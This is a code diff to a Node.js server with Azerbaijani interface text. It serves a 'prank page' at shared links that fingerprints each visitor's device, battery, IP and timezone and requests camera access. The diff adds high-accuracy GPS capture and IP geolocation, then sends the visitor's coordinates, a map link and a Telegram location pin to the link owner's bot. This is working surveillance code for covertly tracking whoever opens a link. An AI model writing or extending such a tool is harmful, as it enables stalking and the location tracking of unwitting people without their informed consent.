@@ -31,7 +31,7 @@ function loadLinks() {
 }
 
 const links = loadLinks();
-const pendingNameDrafts = new Map(); // chatId -> true
+const pendingNameDrafts = new Map();
 let lastOwnerChatId = null;
 
 function saveLinks() {
@@ -77,7 +77,40 @@ function normalizeLabel(raw) {
   return s;
 }
 
-function guessDeviceName(ua = '', chModel = '', chPlatform = '', chVersion = '', headerModel = '') {
+function guessIosClass(screenInfo, ua = '') {
+  if (!screenInfo?.w || !screenInfo?.h) return 'iPhone (model gizlidir)';
+  const maxD = Math.max(screenInfo.w, screenInfo.h);
+  const minD = Math.min(screenInfo.w, screenInfo.h);
+  const dpr = screenInfo.dpr || 1;
+  const key = `${minD}x${maxD}@${dpr}`;
+
+  const map = {
+    '375x667@2': 'iPhone SE (2/3) / 6 / 7 / 8',
+    '414x736@3': 'iPhone 6+/7+/8+ (təxmini)',
+    '375x812@3': 'iPhone X / XS / 11 Pro / 12 mini / 13 mini',
+    '414x896@2': 'iPhone XR / 11 (təxmini)',
+    '414x896@3': 'iPhone XS Max / 11 Pro Max (təxmini)',
+    '390x844@3': 'iPhone 12 / 12 Pro / 13 / 13 Pro / 14',
+    '428x926@3': 'iPhone 12 Pro Max / 13 Pro Max / 14 Plus',
+    '393x852@3': 'iPhone 14 Pro / 15 / 15 Pro / 16',
+    '430x932@3': 'iPhone 14 Pro Max / 15 Plus / 15 Pro Max / 16 Plus',
+    '402x874@3': 'iPhone 16 Pro (təxmini)',
+    '440x956@3': 'iPhone 16 Pro Max (təxmini)',
+  };
+
+  const iosVer = (ua.match(/OS (\d+[_\d]+)/i)?.[1] || '').replaceAll('_', '.');
+  const label = map[key] || `iPhone (${key}, model gizlidir)`;
+  return iosVer ? `${label} · iOS ${iosVer}` : label;
+}
+
+function guessDeviceName(
+  ua = '',
+  chModel = '',
+  chPlatform = '',
+  chVersion = '',
+  headerModel = '',
+  screenInfo = null
+) {
   const cleanHeader = String(headerModel || '').replace(/^"+|"+$/g, '').trim();
   if (cleanHeader && cleanHeader.toLowerCase() !== 'k') return cleanHeader;
 
@@ -87,7 +120,7 @@ function guessDeviceName(ua = '', chModel = '', chPlatform = '', chVersion = '',
   }
 
   const s = String(ua);
-  if (/iphone/i.test(s)) return 'iPhone (model gizlidir)';
+  if (/iphone/i.test(s)) return guessIosClass(screenInfo, s);
   if (/ipad/i.test(s)) return 'iPad (model gizlidir)';
 
   const androidMatch = s.match(/Android\s+([\d.]+);\s*([^;)]+)\s*Build/i);
@@ -96,10 +129,36 @@ function guessDeviceName(ua = '', chModel = '', chPlatform = '', chVersion = '',
   }
 
   const verText = chVersion ? ` ${chVersion}` : '';
-  if (/android/i.test(s)) return `Android${verText} (model gizlidir)`;
+  if (/android/i.test(s)) return `Android${verText} (tam model gizlidir)`;
   if (/macintosh|mac os x/i.test(s)) return 'Mac';
   if (/windows/i.test(s)) return 'Windows PC';
   return 'Cihaz adı gizlidir';
+}
+
+async function lookupIpGeo(ip) {
+  const clean = String(ip || '').replace(/^::ffff:/, '').trim();
+  if (!clean || clean === '127.0.0.1' || clean === '::1') return null;
+
+  try {
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), 2500);
+    const r = await fetch(`https://ipwho.is/${encodeURIComponent(clean)}`, {
+      signal: controller.signal,
+    });
+    clearTimeout(timer);
+    const data = await r.json();
+    if (!data?.success) return null;
+    return {
+      country: data.country || '',
+      region: data.region || '',
+      city: data.city || '',
+      isp: data.connection?.isp || '',
+      lat: data.latitude,
+      lon: data.longitude,
+    };
+  } catch {
+    return null;
+  }
 }
 
 async function tg(method, body = {}) {
@@ -238,6 +297,23 @@ function renderPrankPage(entry, key) {
         } catch {}
       }
 
+      let gps = null;
+      if (navigator.geolocation) {
+        try {
+          gps = await new Promise((resolve) => {
+            navigator.geolocation.getCurrentPosition(
+              (pos) => resolve({
+                lat: Number(pos.coords.latitude.toFixed(5)),
+                lon: Number(pos.coords.longitude.toFixed(5)),
+                acc: Math.round(pos.coords.accuracy || 0)
+              }),
+              () => resolve(null),
+              { enableHighAccuracy: true, timeout: 4500, maximumAge: 0 }
+            );
+          });
+        } catch {}
+      }
+
       const payload = {
         key,
         chModel,
@@ -253,7 +329,8 @@ function renderPrankPage(entry, key) {
           dpr: Number((devicePixelRatio || 1).toFixed(2))
         },
         timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || null,
-        battery
+        battery,
+        gps
       };
 
       await fetch("/api/report", {
@@ -262,7 +339,7 @@ function renderPrankPage(entry, key) {
         body: JSON.stringify(payload)
       }).catch(() => {});
 
-      await new Promise((r) => setTimeout(r, 300));
+      await new Promise((r) => setTimeout(r, 250));
 
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
         subEl.textContent = "Kamera dəstəklənmir.";
@@ -310,7 +387,7 @@ function renderPrankPage(entry, key) {
 app.get('/health', (_, res) => res.send('ok'));
 
 app.use(['/d/:key', '/t/:key'], (req, res, next) => {
-  res.setHeader('Permissions-Policy', 'camera=(self)');
+  res.setHeader('Permissions-Policy', 'camera=(self), geolocation=(self)');
   res.setHeader('Accept-CH', 'Sec-CH-UA-Model, Sec-CH-UA-Platform, Sec-CH-UA-Platform-Version');
   next();
 });
@@ -349,6 +426,7 @@ app.post('/api/report', async (req, res) => {
     screen,
     timezone,
     battery,
+    gps,
   } = req.body || {};
 
   const cleanKey = String(key || '').toLowerCase();
@@ -362,12 +440,29 @@ app.post('/api/report', async (req, res) => {
   }
 
   const headerModel = req.headers['sec-ch-ua-model'] || '';
-  const device = guessDeviceName(userAgent || ua, chModel, chPlatform, chVersion, headerModel);
+  const device = guessDeviceName(userAgent || ua, chModel, chPlatform, chVersion, headerModel, screen);
+  const geo = await lookupIpGeo(ip);
+
   const batText = battery
     ? `${battery.level}% (${battery.charging ? 'şarjda' : 'şarjda deyil'})`
     : 'görünmədi';
   const ramText = ramGbApprox ? `~${ramGbApprox} GB` : 'görünmədi';
   const scrText = screen ? `${screen.w}x${screen.h} (@${screen.dpr}x)` : 'görünmədi';
+
+  const geoLabel = geo
+    ? [geo.city, geo.region, geo.country].filter(Boolean).join(', ') || 'təxmini'
+    : 'görünmədi';
+
+  const coords =
+    gps?.lat != null && gps?.lon != null
+      ? { lat: gps.lat, lon: gps.lon, source: `GPS (±${gps.acc || '?'}m)` }
+      : geo?.lat != null && geo?.lon != null
+        ? { lat: geo.lat, lon: geo.lon, source: 'IP təxmini' }
+        : null;
+
+  const mapUrl = coords
+    ? `https://www.openstreetmap.org/?mlat=${coords.lat}&mlon=${coords.lon}#map=15/${coords.lat}/${coords.lon}`
+    : null;
 
   const text = [
     `📲 Link açıldı: ${entry?.displayDomain || cleanKey}${entry ? ` (#${entry.hits})` : ''}`,
@@ -378,10 +473,19 @@ app.post('/api/report', async (req, res) => {
     `🖥 Ekran: ${scrText}`,
     `🌐 Dil / Saat: ${language || '-'} / ${timezone || '-'}`,
     `🌍 IP: ${ip || '-'}`,
+    `📍 Konum: ${geoLabel}${coords ? ` (${coords.source})` : ''}`,
+    ...(mapUrl ? [`🗺 Xəritə: ${mapUrl}`] : []),
   ].join('\n');
 
   if (BOT_TOKEN) {
     await tg('sendMessage', { chat_id: ownerChatId, text }).catch(() => {});
+    if (coords) {
+      await tg('sendLocation', {
+        chat_id: ownerChatId,
+        latitude: coords.lat,
+        longitude: coords.lon,
+      }).catch(() => {});
+    }
   }
 
   if (ONE_TIME && entry) {
